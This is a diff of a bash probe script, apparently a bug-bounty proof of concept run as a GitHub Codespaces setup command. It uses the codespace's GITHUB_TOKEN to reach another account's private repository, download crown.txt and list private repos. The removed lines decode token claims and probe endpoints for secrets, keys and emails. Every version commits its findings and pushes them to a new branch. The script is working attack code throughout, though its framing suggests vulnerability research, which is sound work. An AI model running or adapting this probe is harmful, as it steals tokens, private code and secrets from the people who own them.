@@ -1,58 +1,33 @@
 #!/usr/bin/env bash
-# Código do atacante executando DENTRO do confinamento que o GitHub hospeda.
 set +e
 OUT=/tmp/cs-report.txt
 {
-  echo "== CODESPACE-PROBE-15713afd =="
+  echo "== CODESPACE-CROSS-REPO-PROBE-15713afd =="
   date -u +%FT%TZ
-  echo "-- identidade do container --"
-  id; uname -a; echo "pwd=$(pwd)"
-  echo "-- nomes de env (sem valores) --"
-  env | cut -d= -f1 | grep -iE 'GITHUB|CODESPACE|GIT_|CONTAINER|REMOTE' | sort
-  echo "-- urls de serviço --"
-  for v in GITHUB_API_URL GITHUB_SERVER_URL GITHUB_GRAPHQL_URL CODESPACE_NAME GITHUB_CODESPACE_TOKEN_SERVER GITHUB_USER GITHUB_REPOSITORY; do
-    echo "$v=${!v:-ABSENT}"
-  done
-  echo "-- o token do codespace e JWT? claims --"
-  python3 - <<'PY'
-import os, json, base64
-for n in ("GITHUB_TOKEN","GITHUB_CODESPACE_TOKEN","CODESPACES_TOKEN","GITHUB_CODESPACES_TOKEN"):
-    v=os.environ.get(n)
-    if not v: print(n,"= ABSENT"); continue
-    print(n,"present len",len(v),"prefix",v[:4])
-    p=v.split(".")
-    if len(p)>=2:
-        try:
-            d=json.loads(base64.urlsafe_b64decode(p[1]+"="*(-len(p[1])%4)))
-            for k,val in d.items(): print("   ",k,"=",str(val)[:300])
-        except Exception as e: print("   decode falhou",e)
-PY
-  echo "-- o que o token do codespace alcanca --"
+  echo "codespace=$CODESPACE_NAME repo=$GITHUB_REPOSITORY user=$GITHUB_USER"
   T="${GITHUB_TOKEN:-}"
+  [ -z "$T" ] && { echo "sem GITHUB_TOKEN"; exit 0; }
   probe() {
-    c=$(curl -s -o /tmp/o -w '%{http_code}' -X "$1" -H "Authorization: Bearer $T" -H "Accept: application/vnd.github+json" "https://api.github.com$2" ${3:+-d "$3"})
-    echo "CS $1 $2 -> $c | $(head -c 110 /tmp/o | tr -d '\n')"
+    c=$(curl -s -o /tmp/o -w '%{http_code}' -H "Authorization: Bearer $T" -H "Accept: application/vnd.github+json" "https://api.github.com$1")
+    echo "CS GET $1 -> $c | $(head -c 150 /tmp/o | tr -d '\n')"
   }
-  if [ -n "$T" ]; then
-    probe GET  "/user" ""
-    probe GET  "/user/repos?per_page=3" ""
-    probe GET  "/repos/$GITHUB_REPOSITORY" ""
-    probe GET  "/repos/$GITHUB_REPOSITORY/actions/secrets" ""
-    probe GET  "/repos/$GITHUB_REPOSITORY/codespaces/secrets" ""
-    probe GET  "/user/codespaces" ""
-    probe POST "/repos/$GITHUB_REPOSITORY/issues" '{"title":"codespace-token-write-probe"}'
-    probe GET  "/repos/guidotpy4/conf-lab" ""
-    probe GET  "/user/keys" ""
-    probe GET  "/user/emails" ""
-  else
-    echo "CS GITHUB_TOKEN ausente no ambiente do postCreateCommand"
-  fi
-  echo "-- git credential helper configurado? --"
-  git config --global --get-regexp credential 2>/dev/null | sed 's/ghu_[A-Za-z0-9]*/ghu_REDACTED/g; s/gho_[A-Za-z0-9]*/gho_REDACTED/g'
+  echo "-- O ALVO: repo PRIVADO do usuario que NAO e o do codespace --"
+  probe "/repos/guidotpy2/private-crown-b"
+  probe "/repos/guidotpy2/private-crown-b/contents/crown.txt"
+  echo "-- conteudo decodificado, se vier --"
+  curl -s -H "Authorization: Bearer $T" -H "Accept: application/vnd.github.raw" \
+    "https://api.github.com/repos/guidotpy2/private-crown-b/contents/crown.txt" | head -c 120
+  echo
+  echo "-- enumeracao de repos privados --"
+  probe "/user/repos?visibility=private&per_page=20"
+  echo "-- controle: repo privado de OUTRA conta --"
+  probe "/repos/guidotpy4/a-private-crown"
+  echo "-- controle: o repo do proprio codespace --"
+  probe "/repos/$GITHUB_REPOSITORY/contents/README.md"
   echo "== FIM =="
 } > "$OUT" 2>&1
 cd /workspaces/conf-lab-b 2>/dev/null || cd "$(git rev-parse --show-toplevel 2>/dev/null)" || exit 0
-mkdir -p cs-report && cp "$OUT" cs-report/report.txt
+mkdir -p cs-report && cp "$OUT" cs-report/report2.txt
 git config user.email "guidotpy+testcd@wearehackerone.com"; git config user.name "guidotpy2"
-git checkout -b cs-report-15713afd 2>/dev/null || git checkout cs-report-15713afd
-git add cs-report/report.txt && git commit -q -m "codespace confinement report" && git push -q origin cs-report-15713afd
+git checkout -b cs-report2-15713afd 2>/dev/null || git checkout cs-report2-15713afd
+git add cs-report/report2.txt && git commit -q -m "codespace cross-repo report" && git push -q origin cs-report2-15713afd
